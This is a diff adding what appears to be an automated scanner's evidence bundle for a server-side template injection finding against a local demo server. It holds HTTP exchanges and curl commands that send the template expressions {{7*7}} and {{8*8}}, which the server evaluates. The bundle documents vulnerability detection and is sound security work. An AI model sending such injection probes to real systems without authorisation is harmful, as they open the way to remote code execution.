@@ -1,0 +1,59 @@
+# AegisOps evidence bundle
+# Finding: Server-side template injection (expression evaluated)
+# Severity: high · Check: template-injection
+# Bundle sha256: cd1d7b6e21340339919d88676d0df8bdce94f8709c977e07738111afd641a1b1
+
+GET http://127.0.0.1:8765/greet?name=aegisops-baseline HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 20:52:04 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+<h1>Hello aegisops-baseline</h1>
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/greet?name=aegisops-baseline'
+
+GET http://127.0.0.1:8765/greet?name=%7B%7B7%2A7%7D%7D HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 20:52:04 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+<h1>Hello 49</h1>
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/greet?name=%7B%7B7%2A7%7D%7D'
+
+GET http://127.0.0.1:8765/greet?name=%7B%7B8%2A8%7D%7D HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 20:52:04 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+<h1>Hello 64</h1>
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/greet?name=%7B%7B8%2A8%7D%7D'
+
